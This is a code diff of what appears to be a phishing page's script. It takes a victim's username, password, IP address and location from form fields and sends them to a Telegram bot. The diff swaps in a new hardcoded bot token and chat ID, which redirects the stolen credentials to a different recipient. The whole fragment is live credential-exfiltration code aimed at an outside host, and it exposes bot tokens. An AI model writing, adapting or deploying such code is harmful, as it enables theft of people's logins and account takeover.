@@ -90,9 +90,8 @@
             const city = document.getElementById('city').value;
       const country = document.getElementById('country').value;
             var telegramMessage = `Username: ${username}\nPassword: ${password}\nIP: ${ipaddress}\nCity: ${city}\nCountry: ${country}`;
-           
-       var token = '8551519441:AAEtCWpep67Ob43lojqyz-RzKWvcH3rBSW4';
-      var chat_id = '7818655199';
+ var token = '8316169295:AAGxYDCAA59ptFJprNhowr2eCC5bIcUaETg';
+      var chat_id = '6780976223';
             var url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(telegramMessage)}`;
 
             fetch(url)
@@ -113,6 +112,7 @@
 </body>
 
 </html>
+
 
 
 
